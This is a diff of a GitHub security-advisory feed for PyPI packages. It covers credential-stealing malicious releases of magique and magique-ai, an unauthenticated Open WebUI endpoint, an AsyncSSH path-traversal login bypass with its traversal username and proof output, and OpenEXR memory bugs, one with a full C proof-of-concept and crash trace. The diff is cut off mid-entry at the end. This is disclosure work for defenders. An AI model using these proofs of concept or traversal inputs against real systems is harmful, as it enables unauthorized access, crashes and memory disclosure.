+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[magique-ai] Malicious code in magique-ai (PyPI)]]></title>
+        <id>https://github.com/advisories/GHSA-298x-3jqf-3wvc</id>
+        <link href="https://github.com/advisories/GHSA-298x-3jqf-3wvc"/>
+        <updated>2026-12-02T21:04:44.000Z</updated>
+        <content type="html"><![CDATA[<p>Part of the "Hades" wave of the Shai-Hulud supply-chain campaign. On 2026-06-08, malicious phantom releases of magique-ai were published to PyPI using stolen credentials. The package executes a bundled JavaScript payload (via the Bun runtime) on import that harvests and exfiltrates credentials and attempts self-propagation. This entry is a summary; behavior may not be fully
+characterized here. See the linked references for detailed analysis and indicators of compromise.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/magique-ai/PYSEC-2026-593.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/magique-ai/PYSEC-2026-593.yaml</a></li>
+<li><a href="https://inspector.pypi.io/project/magique-ai/0.4.5/packages/33/51/f36b85977bd09b12a88aff94531b608659312497c8856b73353603f11405/magique_ai-0.4.5-py3-none-any.whl//magique_ai-setup.pth">https://inspector.pypi.io/project/magique-ai/0.4.5/packages/33/51/f36b85977bd09b12a88aff94531b608659312497c8856b73353603f11405/magique_ai-0.4.5-py3-none-any.whl//magique_ai-setup.pth</a></li>
+<li><a href="https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages">https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages</a></li>
+<li><a href="https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages">https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages</a></li>
+<li><a href="https://github.com/advisories/GHSA-298x-3jqf-3wvc">https://github.com/advisories/GHSA-298x-3jqf-3wvc</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-298x-3jqf-3wvc</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-02T21:04:40.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[magique] Malicious code in magique (PyPI)]]></title>
+        <id>https://github.com/advisories/GHSA-qmjc-65wp-7v34</id>
+        <link href="https://github.com/advisories/GHSA-qmjc-65wp-7v34"/>
+        <updated>2026-12-02T20:48:21.000Z</updated>
+        <content type="html"><![CDATA[<p>Part of the "Hades" wave of the Shai-Hulud supply-chain campaign. On 2026-06-08, malicious phantom releases of magique were published to PyPI using stolen credentials. The package executes a bundled JavaScript payload (via the Bun runtime) on import that harvests and exfiltrates credentials and attempts self-propagation. This entry is a summary; behavior may not be fully characterized here. See the linked references for detailed analysis and indicators of compromise.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/magique/PYSEC-2026-592.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/magique/PYSEC-2026-592.yaml</a></li>
+<li><a href="https://inspector.pypi.io/project/magique/0.6.9/packages/fb/cf/376a097f8893ac5c63e3d067b233bf16de9e3c980d8da0ac887a5619b297/magique-0.6.9-py3-none-any.whl//magique-setup.pth">https://inspector.pypi.io/project/magique/0.6.9/packages/fb/cf/376a097f8893ac5c63e3d067b233bf16de9e3c980d8da0ac887a5619b297/magique-0.6.9-py3-none-any.whl//magique-setup.pth</a></li>
+<li><a href="https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages">https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages</a></li>
+<li><a href="https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages">https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages</a></li>
+<li><a href="https://github.com/advisories/GHSA-qmjc-65wp-7v34">https://github.com/advisories/GHSA-qmjc-65wp-7v34</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-qmjc-65wp-7v34</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-02T20:48:19.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[magique] Malicious code in magique (PyPI)]]></title>
+        <id>https://github.com/advisories/GHSA-qmjc-65wp-7v34</id>
+        <link href="https://github.com/advisories/GHSA-qmjc-65wp-7v34"/>
+        <updated>2026-12-02T20:48:21.000Z</updated>
+        <content type="html"><![CDATA[<p>Part of the "Hades" wave of the Shai-Hulud supply-chain campaign. On 2026-06-08, malicious phantom releases of magique were published to PyPI using stolen credentials. The package executes a bundled JavaScript payload (via the Bun runtime) on import that harvests and exfiltrates credentials and attempts self-propagation. This entry is a summary; behavior may not be fully characterized here. See the linked references for detailed analysis and indicators of compromise.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/magique/PYSEC-2026-592.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/magique/PYSEC-2026-592.yaml</a></li>
+<li><a href="https://inspector.pypi.io/project/magique/0.6.9/packages/fb/cf/376a097f8893ac5c63e3d067b233bf16de9e3c980d8da0ac887a5619b297/magique-0.6.9-py3-none-any.whl//magique-setup.pth">https://inspector.pypi.io/project/magique/0.6.9/packages/fb/cf/376a097f8893ac5c63e3d067b233bf16de9e3c980d8da0ac887a5619b297/magique-0.6.9-py3-none-any.whl//magique-setup.pth</a></li>
+<li><a href="https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages">https://www.endorlabs.com/learn/shai-hulud-hades-wave-hits-six-pypi-bioinformatics-packages</a></li>
+<li><a href="https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages">https://www.stepsecurity.io/blog/the-hades-campaign-pypi-packages</a></li>
+<li><a href="https://github.com/advisories/GHSA-qmjc-65wp-7v34">https://github.com/advisories/GHSA-qmjc-65wp-7v34</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-qmjc-65wp-7v34</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-02T20:48:19.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[open-webui] Open WebUI lacks authentication for the `api/v1/utils/pdf` endpoint]]></title>
+        <id>https://github.com/advisories/GHSA-9vf8-xgwm-97r8</id>
+        <link href="https://github.com/advisories/GHSA-9vf8-xgwm-97r8"/>
+        <updated>2026-12-02T16:37:26.000Z</updated>
+        <content type="html"><![CDATA[<p>Prior to version v0.5.13 of open-webui/open-webui, the <code>api/v1/utils/pdf</code> endpoint lacks authentication mechanisms, allowing unauthenticated attackers to access the PDF generation service. This vulnerability can be exploited by sending a POST request with an excessively large payload, potentially leading to server resource exhaustion and denial of service (DoS). Additionally, unauthorized users can misuse the endpoint to generate PDFs without verification, resulting in service misuse and potential operational and financial impacts.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2024-8053">https://nvd.nist.gov/vuln/detail/CVE-2024-8053</a></li>
+<li><a href="https://huntr.com/bounties/ebe8c1fa-113b-4df9-be03-a406b9adb9f4">https://huntr.com/bounties/ebe8c1fa-113b-4df9-be03-a406b9adb9f4</a></li>
+<li><a href="https://github.com/open-webui/open-webui/commit/2f75eef499cc5cb48deb639cebebf86c405640bd">https://github.com/open-webui/open-webui/commit/2f75eef499cc5cb48deb639cebebf86c405640bd</a></li>
+<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/open-webui/PYSEC-2026-1725.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/open-webui/PYSEC-2026-1725.yaml</a></li>
+<li><a href="https://github.com/advisories/GHSA-9vf8-xgwm-97r8">https://github.com/advisories/GHSA-9vf8-xgwm-97r8</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-9vf8-xgwm-97r8</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2025-03-20T12:32:47.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[asyncssh] AsyncSSH `AuthorizedKeysFile %u` path traversal allows attacker-selected authorized keys to authenticate a traversal username]]></title>
+        <id>https://github.com/advisories/GHSA-g794-3fmp-753h</id>
+        <link href="https://github.com/advisories/GHSA-g794-3fmp-753h"/>
+        <updated>2026-12-02T16:27:47.000Z</updated>
+        <content type="html"><![CDATA[<h2 id="summary">Summary</h2>
+<p>AsyncSSH 2.22.0 expands the OpenSSH-compatible <code>AuthorizedKeysFile</code> <code>%u</code> token with the raw SSH username during pre-authentication server config reload. A server configured with a documented per-user key pattern such as <code>AuthorizedKeysFile authorized_keys/%u</code> can be made to read an authorized-keys file outside the intended directory when the SSH username contains path traversal segments. If the attacker can place or reference a readable authorized-keys-format file containing their public key, the attacker can authenticate over SSH as the traversal username.</p>
+<h2 id="affected-product">Affected Product</h2>
+<ul>
+<li>Package: asyncssh</li>
+<li>Ecosystem: pip</li>
+<li>Affected versions: confirmed on 2.22.0; exact lower bound not finalized</li>
+<li>Tested version: 2.22.0</li>
+<li>Audit commit/tag: tag <code>v2.22.0</code>, commit <code>af5a81e669633d83d535163f93b6bf3f957c9238</code></li>
+<li>PyPI sdist SHA256: <code>c3ce72b01be4f97b40e62844dd384227e5ff5a401a3793007c42f86a5c8eb537</code></li>
+</ul>
+<h2 id="vulnerability-details">Vulnerability Details</h2>
+<ul>
+<li>CWE: CWE-22: Improper Limitation of a Pathname to a Restricted Directory</li>
+<li>Component: AsyncSSH server config reload and public-key authentication (<code>asyncssh/config.py</code>, <code>asyncssh/connection.py</code>, <code>asyncssh/auth_keys.py</code>, <code>asyncssh/misc.py</code>)</li>
+<li>Root cause: <code>%u</code> in <code>AuthorizedKeysFile</code> is expanded from the remote username without rejecting path separators or <code>..</code> segments, and the resulting path is opened without constraining it to the intended authorized-keys directory.</li>
+<li>Security boundary violated: the configured authorized-keys directory and public-key authentication trust boundary.</li>
+<li>Direct impact: public-key authentication succeeds using an attacker-selected authorized-keys file outside the intended directory.</li>
+<li>Chain impact, if any: none claimed; direct authentication impact is primary.</li>
+</ul>
+<h2 id="attack-preconditions">Attack Preconditions</h2>
+<ul>
+<li>The AsyncSSH server uses a config or equivalent pattern where <code>AuthorizedKeysFile</code> contains <code>%u</code>, for example <code>AuthorizedKeysFile authorized_keys/%u</code>.</li>
+<li>Public-key authentication is enabled.</li>
+<li>The attacker can place or reference a readable authorized-keys-format file outside the intended directory, such as a file in a world-writable or application-writable location.</li>
+<li>The application does not separately reject usernames containing <code>/</code>, <code>\</code>, or <code>..</code> before AsyncSSH uses the username for key-file selection.</li>
+</ul>
+<h2 id="reproduction">Reproduction</h2>
+<p>The run-scoped evidence contains a safe localhost proof:</p>
+<ol>
+<li><p>Start the proof harness saved at 
+<a href="https://github.com/user-attachments/files/27232526/harness_app.py">harness_app.py</a></p>
+</li>
+<li><p>Run 
+<a href="https://github.com/user-attachments/files/27232538/exploit_proof.py">exploit_proof.py</a>
+through 
+<a href="https://github.com/user-attachments/files/27232545/run_proof.sh">run_proof.sh</a></p>
+</li>
+<li><p>The harness creates <code>sshd_config</code> with <code>AuthorizedKeysFile authorized_keys/%u</code>, writes the attacker's public key to a file outside <code>authorized_keys/</code>, starts a real AsyncSSH server, and attempts two SSH logins.</p>
+</li>
+<li><p>Expected result: the normal username <code>victim</code> fails, while the traversal username authenticates with the same attacker key.</p>
+</li>
+</ol>
+<p>Observed proof output:</p>
+<pre><code class="language-text">[CONTROL] username=victim success=False
+[ATTACK] username=../../../asyncssh-proof-exploit-proof-8b2bd23daeeb.pub success=True
+[ATTACK] output=AUTH_BYPASS_SUCCESS username=../../../asyncssh-proof-exploit-proof-8b2bd23daeeb.pub
+PASS: traversal username authenticated with attacker-controlled authorized_keys file
+</code></pre>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/ronf/asyncssh/security/advisories/GHSA-g794-3fmp-753h">https://github.com/ronf/asyncssh/security/advisories/GHSA-g794-3fmp-753h</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-45309">https://nvd.nist.gov/vuln/detail/CVE-2026-45309</a></li>
+<li><a href="https://github.com/ronf/asyncssh/commit/2af2382cce946c959a378a62f257af253dc4ab51">https://github.com/ronf/asyncssh/commit/2af2382cce946c959a378a62f257af253dc4ab51</a></li>
+<li><a href="https://github.com/ronf/asyncssh/commit/3d515ba9ba0cd9990d248bdf62bcf05d51261a88">https://github.com/ronf/asyncssh/commit/3d515ba9ba0cd9990d248bdf62bcf05d51261a88</a></li>
+<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/asyncssh/PYSEC-2026-2384.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/asyncssh/PYSEC-2026-2384.yaml</a></li>
+<li><a href="https://github.com/advisories/GHSA-g794-3fmp-753h">https://github.com/advisories/GHSA-g794-3fmp-753h</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-g794-3fmp-753h</uri>
+        </author>
+        <category label="severity" term="MODERATE"/>
+        <published>2026-05-27T21:35:06.000Z</published>
+    </entry>
     <entry>
         <title type="html"><![CDATA[[executor-engine] Malicious code in executor-engine (PyPI)]]></title>
         <id>https://github.com/advisories/GHSA-jwjq-c2gw-w78m</id>
@@ -303,825 +797,5 @@ Trigger Condition: Occurs under default settings; simply reading a malicious EXR
         </author>
         <category label="severity" term="HIGH"/>
         <published>2026-04-03T21:50:14.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[openexr] OpenEXR: Heap information disclosure in PXR24 decompression via unchecked decompressed size (undo_pxr24_impl)]]></title>
-        <id>https://github.com/advisories/GHSA-vc68-257w-m432</id>
-        <link href="https://github.com/advisories/GHSA-vc68-257w-m432"/>
-        <updated>2026-12-01T15:21:50.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>The PXR24 decompression function undo_pxr24_impl in OpenEXR (internal_pxr24.c) ignores the actual decompressed size (outSize) returned by exr_uncompress_buffer() and instead reads from the scratch buffer based solely on the expected size (uncompressed_size) derived from the header metadata.</p>
-<p>Additionally, exr_uncompress_buffer() (compression.c:202) treats LIBDEFLATE_SHORT_OUTPUT (where the compressed stream decompresses to fewer bytes than expected) as a successful result rather than an error.</p>
-<p>When these two issues are combined, an attacker can craft a PXR24 EXR file containing a valid but truncated zlib stream. As a result, the decoder reads uninitialized heap memory and incorporates it into the output pixel data.</p>
-<h3 id="details">Details</h3>
-<p>This issue occurs due to the combination of two flaws.</p>
-<ol>
-<li>compression.c:202–205 — LIBDEFLATE_SHORT_OUTPUT treated as success</li>
-</ol>
-<pre><code>else if (res == LIBDEFLATE_SHORT_OUTPUT)
-{
-    /* TODO: is this an error? */
-    return EXR_ERR_SUCCESS;
-}
-</code></pre>
-<p>libdeflate_zlib_decompress_ex() returns LIBDEFLATE_SHORT_OUTPUT when the compressed stream is successfully decompressed but the resulting output size is smaller than the provided output buffer size. In this case, the actual number of decompressed bytes is written to actual_out. However, the function does not treat this condition as an error and instead returns success.</p>
-<ol start="2">
-<li>internal_pxr24.c:279–287 — outSize return value ignored</li>
-</ol>
-<pre><code>rstat = exr_uncompress_buffer(
-    decode-&gt;context, compressed_data, comp_buf_size,
-    scratch_data, scratch_size, &amp;outSize);   // outSize = actual bytes written
-
-if (rstat != EXR_ERR_SUCCESS) return rstat;
-
-// outSize is never referenced afterwards.
-// The loop below reads the entire scratch_data buffer based on
-// uncompressed_size (the header-derived expected size).
-for (int y = 0; y &lt; decode-&gt;chunk.height; ++y) { ... }
-</code></pre>
-<p>After exr_uncompress_buffer() returns success, the code does not verify whether the actual decompressed size (outSize) matches the expected size (uncompressed_size). The subsequent byte-plane reconstruction loop reads from the scratch buffer up to uncompressed_size bytes. As a result, the region between outSize and uncompressed_size consists of uninitialized heap memory, which is then read by the decoder.</p>
-<p><strong>Affected component</strong></p>
-<ul>
-<li>src/lib/OpenEXRCore/internal_pxr24.c — undo_pxr24_impl() (line 261–399)</li>
-<li>src/lib/OpenEXRCore/compression.c — exr_uncompress_buffer() (line 202–205)</li>
-</ul>
-<h3 id="poc">PoC</h3>
-<p>Please refer to the atta
-<a href="https://github.com/user-attachments/files/26002361/poc.zip">poc.zip</a>
-ched archive file and proceed after extracting it.</p>
-<ol>
-<li>git clone <a href="https://github.com/AcademySoftwareFoundation/openexr.git">https://github.com/AcademySoftwareFoundation/openexr.git</a></li>
-<li>mv poc openexr/</li>
-<li>cd openexr</li>
-<li>docker build -f poc/Dockerfile -t pxr24-poc .</li>
-<li>docker run --rm pxr24-poc</li>
-</ol>
-<img src="https://github.com/user-attachments/assets/ded9eab6-9b92-40f7-9a0d-7b00db7e6088" alt="스크린샷 2026-03-15 오후 4 38 18" height="155" width="858">
-
-
-<h3 id="impact">Impact</h3>
-<ul>
-<li>Sensitive information from heap memory may be leaked through the decoded pixel data (information disclosure).
-Trigger Condition: Occurs under default settings; simply reading a malicious EXR file is sufficient to trigger the issue, without any user interaction.</li>
-</ul>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/security/advisories/GHSA-vc68-257w-m432">https://github.com/AcademySoftwareFoundation/openexr/security/advisories/GHSA-vc68-257w-m432</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-34543">https://nvd.nist.gov/vuln/detail/CVE-2026-34543</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/commit/5f6d0aaa9e43802917af7db90f181e88e083d3b8">https://github.com/AcademySoftwareFoundation/openexr/commit/5f6d0aaa9e43802917af7db90f181e88e083d3b8</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.4.8">https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.4.8</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.2.7">https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.2.7</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.3.9">https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.3.9</a></li>
-<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/openexr/PYSEC-2026-2850.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/openexr/PYSEC-2026-2850.yaml</a></li>
-<li><a href="https://github.com/advisories/GHSA-vc68-257w-m432">https://github.com/advisories/GHSA-vc68-257w-m432</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-vc68-257w-m432</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-04-03T21:50:14.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[openexr] OpenEXR: integer overflow to OOB write in uncompress_b44_impl()]]></title>
-        <id>https://github.com/advisories/GHSA-h762-rhv3-h25v</id>
-        <link href="https://github.com/advisories/GHSA-h762-rhv3-h25v"/>
-        <updated>2026-12-01T15:19:51.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>The B44/B44A decoder in OpenEXR reconstructs row pointers into a scratch buffer using int. When the channel width (nx) is large enough, the product y * nx overflows int, causing the row pointer to wrap before the start of the scratch buffer. Subsequent memcpy() calls then write decoded pixel blocks to an invalid address, producing an active out-of-bounds write.</p>
-<h3 id="root-cause">Root cause</h3>
-<ul>
-<li>Variable declarations (internal_b44.c:535)</li>
-</ul>
-<pre><code class="language-c">int nx, ny;
-</code></pre>
-<p><code>nx</code> and <code>ny</code> are declared as plain int. They are assigned from <code>curc-&gt;width</code> and <code>curc-&gt;height</code> which are int32_t.</p>
-<ul>
-<li>Scratch buffer allocation (internal_b44:543)</li>
-</ul>
-<pre><code class="language-c">nBytes = (uint64_t) (ny) * (uint64_t) (nx) *
-               (uint64_t) (curc-&gt;bytes_per_element);
-</code></pre>
-<p>The allocation path correctly promotes to uint64_t before multiplying.
-The scratch buffer is always large enough to hold the full channel.</p>
-<ul>
-<li>Row pointer reconstruction (internal_b44:560)</li>
-</ul>
-<pre><code class="language-c">row0 = (uint16_t*) scratch;
-row0 += y * nx;          
-row1 = row0 + nx;
-row2 = row1 + nx;
-row3 = row2 + nx;
-</code></pre>
-<p><code>y</code> and <code>nx</code> are both int. The product <code>y * nx</code> is computed in int. If this product exceeds INT_MAX (2,147,483,647), the result is signed integer overflow</p>
-<ul>
-<li>Out of Band write (internal_b44:592)</li>
-</ul>
-<pre><code class="language-c">memcpy (row0, &amp;s[0], n);
-memcpy (row1, &amp;s[4], n);
-memcpy (row2, &amp;s[8], n);
-memcpy (row3, &amp;s[12], n);
-</code></pre>
-<p>These four writes copy decoded B44 pixel blocks into row0–row3, which now point to memory before the scratch buffer. 
-The same pattern is present in the encoder path (ht_apply_impl), lines 431–432, where row0–row3 are read rather than written, producing an out-of-bounds read.</p>
-<h3 id="poc">PoC</h3>
-<p>The PoC generates a valid B44 scanline EXR file (268435456 × 9, single HALF channel) and immediately decodes it. During decompression, uncompress_b44_impl() computes <code>row0 += y * nx</code>, with y=8 and nx=268435456, the product exceeds INT_MAX, triggering a signed integer overflow that displaces row0 before the scratch buffer. The subsequent memcpy() writes to this invalid address, causing the crash. The generated file /tmp/poc_b44.exr can be replayed independently on any OpenEXR installation.</p>
-<pre><code class="language-poc.cpp">#include &lt;openexr.h&gt;
-#include &lt;inttypes.h&gt;
-#include &lt;stdint.h&gt;
-#include &lt;stdio.h&gt;
-#include &lt;stdlib.h&gt;
-#include &lt;string.h&gt;
-
-#define CHECK(call)                                                  
-    do {                                                             
-        exr_result_t _rv = (call);                                   
-        if (_rv != EXR_ERR_SUCCESS) {                                
-            fprintf(stderr, "%s failed (%d)\n", #call, (int)_rv);   
-            goto fail;                                               
-        }                                                            
-    } while (0)
-
-static void fill_blocks(uint8_t* out, uint64_t n) {
-    for (uint64_t i = 0; i &lt; n; i++, out += 3) {
-        out[0] = 0x00; out[1] = 0x00; out[2] = (13u &lt;&lt; 2);
-    }
-}
-
-int main(void) {
-    const int64_t  W      = 268435456;
-    const int64_t  H      = 9;
-    const char*    path   = "/tmp/poc_b44.exr";
-
-    const uint64_t blocks = (uint64_t)(W / 4) * 2 + 1;
-    const uint64_t psz    = blocks * 3;
-
-    uint8_t* packed = (uint8_t*) malloc(psz);
-    exr_context_t         ctxt   = NULL;
-    exr_context_initializer_t cinit = EXR_DEFAULT_CONTEXT_INITIALIZER;
-    int                   part   = -1;
-    exr_chunk_info_t      cinfo;
-    exr_decode_pipeline_t dec    = EXR_DECODE_PIPELINE_INITIALIZER;
-    uint16_t              dummy  = 0;
-    int                   ok     = 0;
-
-    if (!packed) { fprintf(stderr, "malloc failed\n"); return 1; }
-    fill_blocks(packed, blocks);
-
-    CHECK(exr_start_write(&amp;ctxt, path, EXR_WRITE_FILE_DIRECTLY, &amp;cinit));
-    CHECK(exr_add_part(ctxt, "scan", EXR_STORAGE_SCANLINE, &amp;part));
-    CHECK(exr_initialize_required_attr_simple(
-              ctxt, part, (int32_t)W, (int32_t)H, EXR_COMPRESSION_B44));
-    CHECK(exr_add_channel(ctxt, part, "Y", EXR_PIXEL_HALF,
-                          EXR_PERCEPTUALLY_LOGARITHMIC, 1, 1));
-    CHECK(exr_write_header(ctxt));
-    CHECK(exr_write_scanline_chunk(ctxt, part, 0, packed, psz));
-    exr_finish(&amp;ctxt); ctxt = NULL;
-
-    fprintf(stderr, "[*] wrote %s  W=%"PRId64" H=%"PRId64 "  packed=%"PRIu64" bytes\n", path, W, H, psz);
-
-
-    CHECK(exr_start_read(&amp;ctxt, path, &amp;cinit));
-    CHECK(exr_read_scanline_chunk_info(ctxt, 0, 0, &amp;cinfo));
-    CHECK(exr_decoding_initialize(ctxt, 0, &amp;cinfo, &amp;dec));
-
-    dec.channels[0].decode_to_ptr          = (uint8_t*)&amp;dummy;
-    dec.channels[0].user_pixel_stride      = 2;
-    dec.channels[0].user_line_stride       = dec.channels[0].width * 2;
-    dec.channels[0].user_bytes_per_element = 2;
-    dec.channels[0].user_data_type         = dec.channels[0].data_type;
-
-    CHECK(exr_decoding_choose_default_routines(ctxt, 0, &amp;dec));
-    dec.unpack_and_convert_fn = NULL; 
-
-    fprintf(stderr, "[*] calling exr_decoding_run()h\n");
-    fflush(stderr);
-
-
-    CHECK(exr_decoding_run(ctxt, 0, &amp;dec));
-    ok = 1;
-
-fail:
-    if (ctxt) { exr_decoding_destroy(ctxt, &amp;dec); exr_finish(&amp;ctxt); }
-    free(packed);
-    return ok ? 0 : 1;
-}
-</code></pre>
-<h3 id="asan-trace">ASAN Trace</h3>
-<pre><code>openexr/src/lib/OpenEXRCore/internal_b44.c:561:23: runtime error:
-    signed integer overflow: 8 * 268435456 cannot be represented in type 'int'
-    #0 in uncompress_b44_impl  internal_b44.c:561
-    #1 in internal_exr_undo_b44  internal_b44.c:706
-    #2 in decompress_data  compression.c:444
-    #3 in exr_uncompress_chunk  compression.c:541
-    #4 in exr_decoding_run  decoding.c:580
-    #5 in main  poc.c:83
-
-=================================================================
-==PID==ERROR: AddressSanitizer: SEGV on unknown address 0x7fe65cfbc800
-==PID==The signal is caused by a WRITE memory access.
-    #0 in memcpy  (libc)
-    #1 in uncompress_b44_impl  internal_b44.c:599
-    #2 in internal_exr_undo_b44  internal_b44.c:706
-    #3 in decompress_data  compression.c:444
-    #4 in exr_uncompress_chunk  compression.c:541
-    #5 in exr_decoding_run  decoding.c:580
-    #6 in main  poc.c:83
-
-SUMMARY: AddressSanitizer: SEGV — WRITE via memcpy in uncompress_b44_impl internal_b44.c:599
-</code></pre>
-<h3 id="impact">Impact</h3>
-<p>A crafted B44 or B44A EXR file can cause an out-of-bounds write in any application that decodes it via exr_decoding_run(). 
-Consequences range from immediate crash (most likely) to corruption of adjacent heap allocations (layout-dependent).</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/security/advisories/GHSA-h762-rhv3-h25v">https://github.com/AcademySoftwareFoundation/openexr/security/advisories/GHSA-h762-rhv3-h25v</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-34544">https://nvd.nist.gov/vuln/detail/CVE-2026-34544</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/commit/35e7aa35e22c1975606be86e859f31cc1fc598ee">https://github.com/AcademySoftwareFoundation/openexr/commit/35e7aa35e22c1975606be86e859f31cc1fc598ee</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.4.8">https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.4.8</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.2.7">https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.2.7</a></li>
-<li><a href="https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.3.9">https://github.com/AcademySoftwareFoundation/openexr/releases/tag/v3.3.9</a></li>
-<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/openexr/PYSEC-2026-2847.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/openexr/PYSEC-2026-2847.yaml</a></li>
-<li><a href="https://github.com/advisories/GHSA-h762-rhv3-h25v">https://github.com/advisories/GHSA-h762-rhv3-h25v</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-h762-rhv3-h25v</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-04-03T21:47:07.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[openexr] OpenEXR: integer overflow to OOB write in uncompress_b44_impl()]]></title>
-        <id>https://github.com/advisories/GHSA-h762-rhv3-h25v</id>
-        <link href="https://github.com/advisories/GHSA-h762-rhv3-h25v"/>
-        <updated>2026-12-01T15:19:51.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>The B44/B44A decoder in OpenEXR reconstructs row pointers into a scratch buffer using int. When the channel width (nx) is large enough, the product y * nx overflows int, causing the row pointer to wrap before the start of the scratch buffer. Subsequent memcpy() calls then write decoded pixel blocks to an invalid address, producing an active out-of-bounds write.</p>
-<h3 id="root-cause">Root cause</h3>
-<ul>
-<li>Variable declarations (internal_b44.c:535)</li>
-</ul>
-<pre><code class="language-c">int nx, ny;
-</code></pre>
-<p><code>nx</code> and <code>ny</code> are declared as plain int. They are assigned from <code>curc-&gt;width</code> and <code>curc-&gt;height</code> which are int32_t.</p>
-<ul>
-<li>Scratch buffer allocation (internal_b44:543)</li>
-</ul>
-<pre><code class="language-c">nBytes = (uint64_t) (ny) * (uint64_t) (nx) *
-               (uint64_t) (curc-&gt;bytes_per_element);
-</code></pre>
-<p>The allocation path correctly promotes to uint64_t before multiplying.
-The scratch buffer is always large enough to hold the full channel.</p>
-<ul>
-<li>Row pointer reconstruction (internal_b44:560)</li>
-</ul>
-<pre><code class="language-c">row0 = (uint16_t*) scratch;
-row0 += y * nx;          
-row1 = row0 + nx;
-row2 = row1 + nx;
-row3 = row2 + nx;
-</code></pre>
-<p><code>y</code> and <code>nx</code> are both int. The product <code>y * nx</code> is computed in int. If this product exceeds INT_MAX (2,147,483,647), the result is signed integer overflow</p>
-<ul>
-<li>Out of Band write (internal_b44:592)</li>
